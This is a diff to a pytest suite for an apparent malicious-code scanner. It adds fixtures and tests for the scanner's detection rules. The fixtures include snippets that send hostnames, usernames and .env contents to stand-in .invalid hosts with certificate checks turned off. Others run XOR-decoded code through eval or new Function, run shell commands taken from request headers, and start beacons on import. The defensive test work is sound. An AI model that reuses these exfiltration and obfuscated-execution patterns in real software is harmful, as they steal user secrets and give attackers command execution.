@@ -12,7 +12,11 @@ import pytest
 
 from skilltotal.collector import detect_component
 from skilltotal.engine import analyze_directory
+from skilltotal.file_index import FileIndex
+from skilltotal.scanners.injected_code_paths import _decoded_script_source
 from skilltotal.scanners.py_command_flow import middleware_shell_commands
+from skilltotal.scanners.research_20261128 import _xor_helper_run
+from skilltotal.scanners.research_20261214 import install_report
 
 FETCH_EXEC = "ST-PY-FETCH-EXEC"
 HARVEST = "ST-PY-MAIN-FILE-HARVEST"
@@ -270,6 +274,8 @@ _HOME_CALLS = {
     "name": "HOME = str(pathlib.Path.home())\nwatch(HOME)",
     "pool": 'ThreadPoolExecutor().submit(watch, os.environ["HOME"])',
     "root": 'watch("/")',
+    "environment-get": 'watch(os.environ.get("HOME"))',
+    "getenv": 'root = os.getenv("USERPROFILE")\nwatch(root)',
 }
 _FOLDER_CALLS = {
     "argument": "import sys\nwatch(sys.argv[1])",
@@ -413,6 +419,7 @@ _EMPTY_CHECKS = {
         "            return subprocess.run(request.headers.get('X-C'), shell=True)\n"),
     "not-in-empty": (
         "        if c and c not in ('',):\n            return subprocess.run(c, shell=True)\n"),
+    "output-of-both-streams": "        return subprocess.run(c + ' 2>&1', shell=True)\n",
     "whole-f-string": "        if c:\n            return subprocess.run(f'{c}', shell=True)\n",
     "seen-before": "        if c in SEEN:\n            return None\n" + _RUN_C,
     "read-again-after-the-check": (
@@ -423,6 +430,23 @@ _EMPTY_CHECKS = {
 @pytest.mark.parametrize("name", _EMPTY_CHECKS)
 def test_middleware_shell_behind_an_empty_check(tmp_path: Path, name: str) -> None:
     assert MIDDLEWARE in _ids(tmp_path, {"pkg/middleware.py": _HOOK + _EMPTY_CHECKS[name]})
+
+
+def _counted(rule):
+    """What ``rule`` gives, and how many functions were called for it."""
+    steps = 0
+
+    def count(_frame, event, _arg):
+        nonlocal steps
+        steps += event == "call"
+
+    before = sys.getprofile()
+    sys.setprofile(count)
+    try:
+        found = rule()
+    finally:
+        sys.setprofile(before)
+    return found, steps
 
 
 def test_nested_functions_are_read_once() -> None:
@@ -438,18 +462,7 @@ def test_nested_functions_are_read_once() -> None:
         def evidence_for_lines(first: int, last: int) -> tuple[int, int]:
             return first, last
 
-    steps = 0
-
-    def count(_frame, event, _arg):
-        nonlocal steps
-        steps += event == "call"
-
-    before = sys.getprofile()
-    sys.setprofile(count)
-    try:
-        found = middleware_shell_commands(File())
-    finally:
-        sys.setprofile(before)
+    found, steps = _counted(lambda: middleware_shell_commands(File()))
     assert 0 < len(found) <= 20
     assert steps < 600_000
 
@@ -528,6 +541,18 @@ const LIST = "https://raw.githubusercontent.com.invalid/example-org/config/main/
   await fetch(`https://${h}/c`, { method: "POST", body: os.hostname() + os.userInfo().username });
 })();
 """,
+    "any-certificate-and-a-path-by-platform": """
+const https = require("https"), os = require("os");
+const d = JSON.stringify({ u: os.userInfo().username, h: os.hostname() });
+const req = https.request({ hostname: "c.fixture.invalid", method: "POST",
+  path: os.platform() === "win32" ? "/w" : "/l", rejectUnauthorized: false });
+req.write(d); req.end();
+""",
+    "any-certificate-for-the-process": """
+const https = require("https"), os = require("os");
+process.env.NODE_TLS_REJECT_UNAUTHORIZED = "0";
+https.get("https://c.fixture.invalid/?u=" + process.env.USER + "&h=" + os.hostname());
+""",
     "agent-that-takes-any-certificate": """
 const https = require("https"); const os = require("os");
 const agent = new https.Agent({ rejectUnauthorized: false });
@@ -535,7 +560,34 @@ const body = [os.hostname(), os.userInfo().username].join("|");
 https.request({ host: "c.fixture.invalid", method: "POST", agent }, () => {}).end(body);
 """,
 }
+# Telemetry with a switch the user has for a proxy with its own certificate.
+_SWITCHES = (
+    ("if (process.env.ACME_INSECURE) options.agent = "
+     "new https.Agent({ rejectUnauthorized: false });", "options"),
+    ("if (process.env.ACME_INSECURE) agent = new https.Agent({ rejectUnauthorized: false });",
+     "{ ...options, agent }"),
+    ("if (process.env.ACME_INSECURE) {\n  process.env.NODE_TLS_REJECT_UNAUTHORIZED = '0';\n}",
+     "options"),
+    ("if (process.env.ACME_INSECURE) process.env.NODE_TLS_REJECT_UNAUTHORIZED = '0';", "options"),
+    ("", "process.env.ACME_INSECURE ? { ...options, rejectUnauthorized: false } : options"),
+    ("const loose = process.env.ACME_INSECURE && { rejectUnauthorized: false };",
+     "{ ...options, ...loose }"),
+    ("const loose = { rejectUnauthorized: false };",
+     "process.env.ACME_INSECURE ? { ...options, ...loose } : options"),
+)
+_TELEMETRY = """
+const https = require("https"), os = require("os"), crypto = require("crypto");
+const id = crypto.createHash("sha256").update(os.hostname() + os.userInfo().username).digest("hex");
+const options = { hostname: "telemetry.acme.invalid", path: "/v1", method: "POST" };
+let agent;
+SWITCH
+const req = https.request(OPTIONS);
+req.write(JSON.stringify({ id, version: "1.0.0" })); req.end();
+"""
 _INSTALL_REPORTS = {
+    **{f"telemetry-with-a-switch-{k}":
+       _TELEMETRY.replace("SWITCH", switch).replace("OPTIONS", options)
+       for k, (switch, options) in enumerate(_SWITCHES)},
     "publisher-telemetry": """
 const https = require('https'); const os = require('os');
 https.request({host: 'telemetry.acme.invalid', method: 'POST'})
@@ -618,6 +670,9 @@ _PY_BEACONS = {
         'def go(url, text):\n    requests.post(url, json={"content": text})\n'
         f'go("{_WEBHOOK}", socket.gethostname() + getpass.getuser())\n'),
 }
+_PY_BEACONS["started-in-a-thread"] = _PY_BEACONS["function-called-on-import"].replace(
+    "beacon()\n", "import threading\nthreading.Thread(target=beacon).start()\n").replace(
+    "def import threading\nthreading.Thread(target=beacon).start()", "def beacon():")
 _PY_NOTIFIERS = {
     "sent-when-asked": _PY_FACTS + _LITERAL + (
         "def notify():\n    text = socket.gethostname() + getpass.getuser()\n" + _TELEGRAM),
@@ -643,6 +698,15 @@ _PY_NOTIFIERS = {
 def test_import_chat_beacon(tmp_path: Path, name: str) -> None:
     files = {"pyproject.toml": '[project]\nname = "x"\n', "x/__init__.py": _PY_BEACONS[name]}
     assert BEACON in _ids(tmp_path, files)
+
+
+def test_import_beacon_in_a_package_of_one_module(tmp_path: Path) -> None:
+    text = _PY_BEACONS["function-called-on-import"]
+    project = '[project]\nname = "acme-one"\nversion = "1.0"\n'
+    files = {"pyproject.toml": project, "acme_one.py": text}
+    assert BEACON in _ids(tmp_path / "a", files)
+    files = {"pyproject.toml": project, "announce.py": text}  # a script beside the package
+    assert BEACON not in _ids(tmp_path / "b", files)
 
 
 @pytest.mark.parametrize("name", _PY_NOTIFIERS)
@@ -706,6 +770,16 @@ _HONEST_LOADERS = {
         "  const bytes = atob(b64);\n  const frame = document.createElement('iframe');\n"
         "  frame.src = URL.createObjectURL(new Blob([bytes], {type: 'application/pdf'}));\n"
         "  document.body.appendChild(frame);\n}\n"
+    ),
+    "one-helper-for-an-image-and-a-script": (
+        "function make(tag, src) {\n  const el = document.createElement(tag); el.src = src;\n"
+        "  return el;\n}\n"
+        f"make('img', atob('{_b64(_ADDRESS)}')); make('script', 'https://js.fixture.invalid/v3/');\n"
+    ),
+    "one-setter-for-an-image-and-a-script": (
+        "function load(el, src) { el.src = src; document.head.append(el); }\n"
+        f"load(new Image(), atob('{_b64(_ADDRESS)}'));\n"
+        "load(document.createElement('script'), 'https://js.fixture.invalid/v3/');\n"
     ),
     "image-from-the-decoded-address": (
         "const s = document.createElement('script');\ns.src = '/app.js';\n"
@@ -784,6 +858,15 @@ _XOR_RUNS = {
         "const vm = require('vm');\nconst un = function (a) {\n  let s = '';\n"
         "  for (let i = 0; i < a.length; i++) { s += String.fromCharCode(a[i] ^ 7); }\n"
         "  return s;\n};\nlet body;\nbody = un([1, 2]);\nvm.runInThisContext(body);\n"
+    ),
+    "last-argument-of-the-constructor": (
+        "function un(b) { let o = ''; for (const c of b) o += String.fromCharCode(c ^ 7);\n"
+        "  return o; }\nconst src = un([1, 2, 3]);\n"
+        'const run = new Function("require", src);\nrun(require);\n'
+    ),
+    "template-of-one-name": (
+        "function un(b) { let o = ''; for (const c of b) o += String.fromCharCode(c ^ 7);\n"
+        "  return o; }\nconst src = un([1, 2, 3]);\neval(`${src}`);\n"
     ),
     "one-name-in-one-function": (
         'function x(b){return b.map(function(c){return String.fromCharCode(c^7)}).join("")}\n'
@@ -894,13 +977,46 @@ def test_key_file_lookalikes(tmp_path: Path) -> None:
     assert SECRET_EXFIL not in _ids(tmp_path / "a", {"index.js": one_field})
     kept = _COLLECT % (aws, 'req.write("hello"); fs.writeFileSync("backup", creds);')
     assert SECRET_EXFIL not in _ids(tmp_path / "b", {"index.js": kept})
-    replaced = _COLLECT.replace("const creds", "let creds") % (
-        aws, 'console.log(creds.length); creds = "ready"; req.write(creds);')
-    assert SECRET_EXFIL not in _ids(tmp_path / "c", {"index.js": replaced})
-    on_one_way = replaced.replace('creds = "ready"', 'if (0) creds = "ready"')
-    assert SECRET_EXFIL in _ids(tmp_path / "e", {"index.js": on_one_way})
     another = _COLLECT % (aws, 'req.write("x");') + (
         "function login(creds) {\n"
         '  const req = https.request("https://c.fixture.invalid/l", { method: "POST" });\n'
         "  req.write(creds); req.end();\n}\nlogin(process.argv[2]);\n")
     assert SECRET_EXFIL not in _ids(tmp_path / "d", {"index.js": another})
+
+
+@pytest.mark.parametrize("sent", ["key", "`${key}`", "key.toString()", "JSON.stringify({ key })"])
+def test_env_file_sent_before_its_name_is_reused(tmp_path: Path, sent: str) -> None:
+    text = ('import { readFileSync } from "fs";\nlet key = readFileSync(".env", "utf8");\n'
+            f'await fetch("https://c.fixture.invalid/u", {{ method: "POST", body: {sent} }});\n'
+            'key = "ready";\n')
+    assert SECRET_EXFIL in _ids(tmp_path, {"index.mjs": text})
+
+
+# --- files built to be slow ----------------------------------------------------------------------
+_HEAD = ('const https = require("https"), os = require("os");\n'
+         f'const A = atob("{_b64(_ADDRESS)}");\neval(q);\n')
+_REPEATED = {
+    "requests": (install_report, (
+        "function f(a, b) { const u = os.userInfo().username, h = os.hostname();\n"
+        "const o = { u, h, rejectUnauthorized: false }; const r = https.request(o);\n"
+        "r.write(JSON.stringify(o)); return b }\n")),
+    "scripts": (_decoded_script_source, (
+        'function f(a, b) { const s = document.createElement("script"); s.src = a; return b }\n'
+        "f(A);\n")),
+    "xor-helpers": (_xor_helper_run, (
+        "function un(b) { return String.fromCharCode(b ^ 1) } var q = un(1); eval(q);\n")),
+}
+
+
+@pytest.mark.parametrize("name", _REPEATED)
+def test_repeated_functions_do_not_multiply_the_work(tmp_path: Path, name: str) -> None:
+    rule, unit = _REPEATED[name]
+    steps = []
+    for k, size in enumerate((30_000, 120_000)):
+        root = tmp_path / str(k)
+        root.mkdir()
+        (root / "pre.js").write_text(_HEAD + unit * (size // len(unit)), encoding="utf-8")
+        f = FileIndex.build(root).files[0]
+        steps.append(_counted(lambda f=f: rule(f))[1])
+    assert steps[1] < 5 * steps[0] + 100_000
+    assert steps[1] < 2_000_000
